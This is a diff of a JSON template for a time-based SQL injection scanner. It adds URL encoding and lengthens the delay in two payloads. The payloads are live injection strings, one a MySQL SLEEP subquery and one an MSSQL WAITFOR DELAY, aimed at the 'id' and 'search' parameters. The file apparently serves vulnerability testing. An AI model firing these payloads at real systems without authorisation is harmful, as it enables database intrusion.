@@ -3,13 +3,14 @@
   "type": "sqli-timebased",
   "cwe": "CWE-89",
   "severity": "medium",
+  "encoders": ["url_encode"],
   "fuzz_params": {
     "id": "1",
     "search": "test"
   },
   "payloads": [
-    "1' AND (SELECT * FROM (SELECT(SLEEP(2)))a)--",
-    "1 WAITFOR DELAY '0:0:2'--"
+    "1' AND (SELECT * FROM (SELECT(SLEEP(5)))a)--",
+    "1 WAITFOR DELAY '0:0:5'--"
   ],
   "signatures": []
 }
